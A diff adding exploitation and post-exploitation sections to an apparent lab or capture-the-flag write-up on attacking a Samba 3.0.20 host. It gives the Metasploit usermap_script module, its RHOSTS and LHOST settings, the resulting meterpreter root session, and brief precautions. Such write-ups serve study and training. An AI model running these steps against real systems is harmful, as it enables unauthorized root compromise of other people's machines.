@@ -48,7 +48,7 @@ After a successful ping with 0% packet loss nmap [network mapper] was then used 
   * challenge response - supported
  
 
-# ENUMARATION
+# 2 ENUMARATION
 
 
 This meant I could then test the smb with the smbclient tool since a guest account can be used , just to test the scope of what could be done .
@@ -73,7 +73,51 @@ After a successful entry i tried different commands such as to request for speci
 
 (smbmap -H <target - ip> ) was tested but failed 
 
-# EXPLOITATION
+# 3 EXPLOITATION
 
 I then used searchsploit to see whether the version had previous exploits (searchsploit samba 3.0.20)
+
+An exploit title named samba 3.0.20 < 3.0.25 rc 3 - username map script command execution (Metasploit)
+
+I then launched the metasploit framework to get more information about the exploit .
+
+* msfconsole
+
+* search samba 3.0.20
+
+* Exploit gained
+
+* use/exploit/multi/samba/usermap_script
+
+* parameters required the RHOSTS <target-ip> , LHOST <attaacker-machine-ip>
+
+* set RHOSTS <target-ip>
+
+* set LHOST <attacker-ip>
+
+* exploit
+
+* The exploit successfully run and a meterpreter session was started
+
+# 4 POST-EXPLOITATION
+
+* FINDINGS
+
+ * Root access was gained
+
+ * All files could be accessed
+
+ * I had read write access on all directories and files
+
+ * IP and MAC address were revealed
+
+ * I had all administrative priviledges
+
+# PRECAUTIONS TO BE TAKEN AGAINST THIS 
+
+* close un used ports
+
+* update software regulary
+
+* set up firewalls to filter network traffic
 
